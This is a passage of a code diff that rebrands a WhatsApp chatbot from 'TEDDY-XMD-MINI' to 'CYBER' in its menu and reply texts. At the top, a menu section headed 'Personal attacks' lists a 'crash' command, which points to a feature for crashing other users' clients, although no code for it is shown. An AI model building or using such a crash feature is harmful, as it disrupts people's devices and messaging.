 │ ◈ *𝗣𝗘𝗥𝗦𝗢𝗡𝗔𝗟 𝗔𝗧𝗧𝗔𝗖𝗞𝗦*
 │❖ ${prefix}crash
@@ -6500,9 +6500,9 @@ case 'CYBERdownload': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6513,17 +6513,17 @@ case 'CYBERdownload': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐃𝐎𝐖𝐍𝐋𝐎𝐀𝐃* ◆━━┓
+┏━━◆ *CYBER - 𝐃𝐎𝐖𝐍𝐋𝐎𝐀𝐃* ◆━━┓
 │❖ ${prefix}apk
 │❖ ${prefix}apkdl
 │❖ ${prefix}facebook
@@ -6609,9 +6609,9 @@ case 'CYBERfun': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6622,17 +6622,17 @@ case 'CYBERfun': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐅𝐔𝐍* ◆━━┓
+┏━━◆ *CYBER - 𝐅𝐔𝐍* ◆━━┓
 │❖ ${prefix}8ball
 │❖ ${prefix}advice
 │❖ ${prefix}ascii
@@ -6710,9 +6710,9 @@ case 'CYBERgame': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6723,17 +6723,17 @@ case 'CYBERgame': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐆𝐀𝐌𝐄𝐒* ◆━━┓
+┏━━◆ *CYBER - 𝐆𝐀𝐌𝐄𝐒* ◆━━┓
 │❖ ${prefix}coin
 │❖ ${prefix}coinbattle
 │❖ ${prefix}dice
@@ -6805,9 +6805,9 @@ case 'CYBERgroup': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6818,17 +6818,17 @@ case 'CYBERgroup': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐆𝐑𝐎𝐔𝐏* ◆━━┓
+┏━━◆ *CYBER - 𝐆𝐑𝐎𝐔𝐏* ◆━━┓
 │❖ ${prefix}add
 │❖ ${prefix}antibot
 │❖ ${prefix}antibadword
@@ -6947,9 +6947,9 @@ case 'CYBERlogo': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6960,17 +6960,17 @@ case 'CYBERlogo': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐋𝐎𝐆𝐎* ◆━━┓
+┏━━◆ *CYBER - 𝐋𝐎𝐆𝐎* ◆━━┓
 │❖ ${prefix}advancedglow
 │❖ ${prefix}blackpinklogo
 │❖ ${prefix}blackpinkstyle
@@ -7070,9 +7070,9 @@ case 'CYBERowner': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -7083,17 +7083,17 @@ case 'CYBERowner': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐎𝐖𝐍𝐄𝐑* ◆━━┓
+┏━━◆ *CYBER - 𝐎𝐖𝐍𝐄𝐑* ◆━━┓
 │❖ .
 │❖ ${prefix}addsudo
 │❖ ${prefix}apistatus
@@ -7200,9 +7200,9 @@ case 'CYBERsticker': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -7213,17 +7213,17 @@ case 'CYBERsticker': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐒𝐓𝐈𝐂𝐊𝐄𝐑* ◆━━┓
+┏━━◆ *CYBER - 𝐒𝐓𝐈𝐂𝐊𝐄𝐑* ◆━━┓
 │❖ ${prefix}awoo
 │❖ ${prefix}bite
 │❖ ${prefix}blush
@@ -7320,9 +7320,9 @@ case 'CYBERtool': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -7333,17 +7333,17 @@ case 'CYBERtool': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐓𝐎𝐎𝐋𝐒* ◆━━┓
+┏━━◆ *CYBER - 𝐓𝐎𝐎𝐋𝐒* ◆━━┓
 │❖ ${prefix}calculate
 │❖ ${prefix}calculator
 │❖ ${prefix}carimage
@@ -7438,9 +7438,9 @@ case 'CYBERvoice': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -7451,17 +7451,17 @@ case 'CYBERvoice': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐕𝐎𝐈𝐂𝐄* ◆━━┓
+┏━━◆ *CYBER - 𝐕𝐎𝐈𝐂𝐄* ◆━━┓
 │❖ ${prefix}bass
 │❖ ${prefix}blown
 │❖ ${prefix}deep
@@ -7534,9 +7534,9 @@ case 'CYBERother': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -7547,17 +7547,17 @@ case 'CYBERother': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐎𝐓𝐇𝐄𝐑* ◆━━┓
+┏━━◆ *CYBER - 𝐎𝐓𝐇𝐄𝐑* ◆━━┓
 │❖ ${prefix}😭
 │❖ ${prefix}account
 │❖ ${prefix}alive
@@ -7621,7 +7621,7 @@ case 'CYBERother': {
 ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xvideos\n│❖ ' + prefix + 'xvideodl\n│❖ ' + prefix + 'xvideosearch\n│❖ ' + prefix + 'xnxxsearch\n│❖ ' + prefix + 'xnxx' : '│🔒 *Locked Commands*\n│  Use .addkey to access these'}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 📺 TV CHANNELS* ◆━━┓
+┏━━◆ *CYBER - 📺 TV CHANNELS* ◆━━┓
 │❖ ${prefix}tvmenu
 │  ↳ _See all 91 Pakistan channels_
 │❖ ${prefix}tv [channel name]
@@ -7679,7 +7679,7 @@ case 'pktv': {
 
         const catEmoji = { News: '📰', Entertainment: '🎭', Music: '🎵', Religious: '🕌', Sports: '⚽', Kids: '🧒', Other: '📡' };
 
-        let menuText = `📺 *TEDDY-XMD TV — Pakistan Live Channels*\n`;
+        let menuText = `📺 *CYBER TV — Pakistan Live Channels*\n`;
         menuText += `🇵🇰 Total: *${channels.length} Channels*\n`;
         menuText += `━━━━━━━━━━━━━━━━━━━━━━\n\n`;
 
@@ -7707,7 +7707,7 @@ case 'pktv': {
 case 'tv':
 case 'livetv':
 case 'watchtv': {
-    if (!text) return reply(`📺 *TEDDY-XMD Live TV*\n\nUsage: ${prefix}tv [channel name]\n\nExamples:\n• ${prefix}tv geo news\n• ${prefix}tv ary news\n• ${prefix}tv hum tv\n• ${prefix}tv ptv sports\n\nType *${prefix}tvmenu* to see all channels`);
+    if (!text) return reply(`📺 *CYBER Live TV*\n\nUsage: ${prefix}tv [channel name]\n\nExamples:\n• ${prefix}tv geo news\n• ${prefix}tv ary news\n• ${prefix}tv hum tv\n• ${prefix}tv ptv sports\n\nType *${prefix}tvmenu* to see all channels`);
 
     try {
         await devtrust.sendMessage(m.chat, { react: { text: '📺', key: m.key } });
@@ -7774,7 +7774,7 @@ case 'getbot':
 case 'gellltbot':
 case 'freebot': {
     let botInfo = 
-`*TEDDY-XMD — Bot Deployment*
+`*CYBER — Bot Deployment*
 
 Interested in deploying your own WhatsApp bot?
 The process is simple and takes less than 2 minutes.
@@ -7783,7 +7783,7 @@ The process is simple and takes less than 2 minutes.
 
 ▸ Your instance will be ready immediately.
 
-Use *${prefix}TEDDY-XMD* to see all menu.`;
+Use *${prefix}CYBER* to see all menu.`;
 
     reply(botInfo);
 }
@@ -8398,7 +8398,7 @@ case "mathfact": {
         "In binary, the number 13 is written as 1101."
     ];
     const fact = facts[Math.floor(Math.random() * facts.length)];
-    reply(`🧮 *TEDDY-XMD Math Fact*\n\n${fact}\n\n💡 *Random number knowledge, just for you*`);
+    reply(`🧮 *CYBER Math Fact*\n\n${fact}\n\n💡 *Random number knowledge, just for you*`);
 }
 break;
 
@@ -8415,7 +8415,7 @@ case "recipe-ingredient": {
             .map((m, i) => `${i+1}. *${m.strMeal}*`)
             .join("\n");
         
-        const caption = `🍳 *TEDDY-XMD Recipes*
+        const caption = `🍳 *CYBER Recipes*
         
 🔍 *Ingredient:* ${text}
 
@@ -8445,7 +8445,7 @@ case 'manga': {
         
         if (!data) return reply("🔍 *Manga not found* • Try a different title");
         
-        let mangaInfo = `📚 *TEDDY-XMD Manga*
+        let mangaInfo = `📚 *CYBER Manga*
         
 📌 *${data.title}*
 ━━━━━━━━━━━━
@@ -8506,7 +8506,7 @@ case 'paptt': {
         await devtrust.sendMessage(m.chat, 
             addNewsletterContext({
                 video: { url: url },
-                caption: "🎬 *TEDDY-XMD Media*"
+                caption: "🎬 *CYBER Media*"
             }), 
             { quoted: m }
         );
@@ -8514,7 +8514,7 @@ case 'paptt': {
         await devtrust.sendMessage(m.chat, 
             addNewsletterContext({
                 image: { url: url },
-                caption: "📸 *TEDDY-XMD Media*"
+                caption: "📸 *CYBER Media*"
             }), 
             { quoted: m }
         );
@@ -8536,7 +8536,7 @@ case "ascii": {
 
         await devtrust.sendMessage(m.chat,
             addNewsletterContext({
-                text: `🎨 *TEDDY-XMD ASCII*\n\n\`\`\`${art}\`\`\``
+                text: `🎨 *CYBER ASCII*\n\n\`\`\`${art}\`\`\``
             }),
             { quoted: m }
         );
@@ -8582,7 +8582,7 @@ case 'ship': {
     let percentage = Math.floor(Math.random() * 100) + 1;
     let bar = "❤️".repeat(Math.floor(percentage / 10)) + "🤍".repeat(10 - Math.floor(percentage / 10));
     
-    reply(`💞 *TEDDY-XMD Ship*\n\n${name1} 💘 ${name2}\n\nCompatibility: *${percentage}%*\n${bar}`);
+    reply(`💞 *CYBER Ship*\n\n${name1} 💘 ${name2}\n\nCompatibility: *${percentage}%*\n${bar}`);
 }
 break;
 
@@ -8590,7 +8590,7 @@ case 'rewrite': {
     if (!text) return reply(`✍️ *Usage:* ${command} your text here`);
     try {
         const answer = await askPrinceAI('openai', `Rewrite the following text to be clear, grammatically correct and well-structured. Only return the rewritten text, nothing else:\n"${text}"`);
-        reply(`✍️ *TEDDY-XMD Rewrite*\n\n${answer}`);
+        reply(`✍️ *CYBER Rewrite*\n\n${answer}`);
     } catch (e) {
         console.error('Rewrite AI error:', e.message);
         reply("⚠️ *Rewrite failed* • Editor is on break");
@@ -8604,7 +8604,7 @@ case 'rate': {
     let percentage = Math.floor(Math.random() * 100) + 1;
     let bar = "⭐".repeat(Math.floor(percentage / 10)) + "✩".repeat(10 - Math.floor(percentage / 10));
     
-    reply(`📊 *TEDDY-XMD Rate*\n\n${text}\n\n*${percentage}%* ${bar}`);
+    reply(`📊 *CYBER Rate*\n\n${text}\n\n*${percentage}%* ${bar}`);
 }
 break;
 
@@ -8613,7 +8613,7 @@ case "solve": {
     const b = Math.floor(Math.random() * 50) + 1;
     const answer = a + b;
     
-    reply(`➕ *TEDDY-XMD Math*\n\nSolve: ${a} + ${b}\nReply with: mathanswer ${answer}`);
+    reply(`➕ *CYBER Math*\n\nSolve: ${a} + ${b}\nReply with: mathanswer ${answer}`);
 }
 break;
 
@@ -8622,7 +8622,7 @@ case 'story': {
     
     try {
         const answer = await askPrinceAI('openai', `Write a short creative story (150 words maximum) about: ${text}. Make it engaging with a clear beginning, middle and end.`);
-        reply(`📖 *TEDDY-XMD Story*\n\n${answer}`);
+        reply(`📖 *CYBER Story*\n\n${answer}`);
     } catch (e) {
         console.error('Story AI error:', e.message);
         reply("⚠️ *Storyteller is sleeping* • Try again later");
@@ -8651,7 +8651,7 @@ case 'wouldyou': {
         ];
         
         const randomQ = questions[Math.floor(Math.random() * questions.length)];
-        reply(`🤔 *TEDDY-XMD Would You Rather*\n\nWould you rather ${randomQ}`);
+        reply(`🤔 *CYBER Would You Rather*\n\nWould you rather ${randomQ}`);
     } catch (e) {
         console.error(e);
         reply("⚠️ *Question generator failed* • Try again later");
@@ -8764,7 +8764,7 @@ case 'tod': {
     
     const list = type === "truth" ? todTruths : todDares;
     const pick = list[Math.floor(Math.random() * list.length)];
-    reply(`🎲 *TEDDY-XMD ${type.toUpperCase()}*\n\n${pick}`);
+    reply(`🎲 *CYBER ${type.toUpperCase()}*\n\n${pick}`);
 }
 break;
 
@@ -8777,7 +8777,7 @@ case 'github': {
         
         if (!user || !user.login) return reply("🔍 *User not found*");
         
-        let profileInfo = `👨‍💻 *TEDDY-XMD GitHub*\n\n` +
+        let profileInfo = `👨‍💻 *CYBER GitHub*\n\n` +
             `📌 *${user.name || user.login}*\n` +
             `📍 ${user.location || "Location hidden"}\n` +
             `📦 Repos: ${user.public_repos} | 👥 Followers: ${user.followers}\n` +
@@ -8809,7 +8809,7 @@ case 'npm': {
         let latestVersion = data['dist-tags']?.latest;
         let info = data.versions[latestVersion];
         
-        let npmInfo = `📦 *TEDDY-XMD NPM*\n\n` +
+        let npmInfo = `📦 *CYBER NPM*\n\n` +
             `📌 *${data.name}* v${latestVersion}\n` +
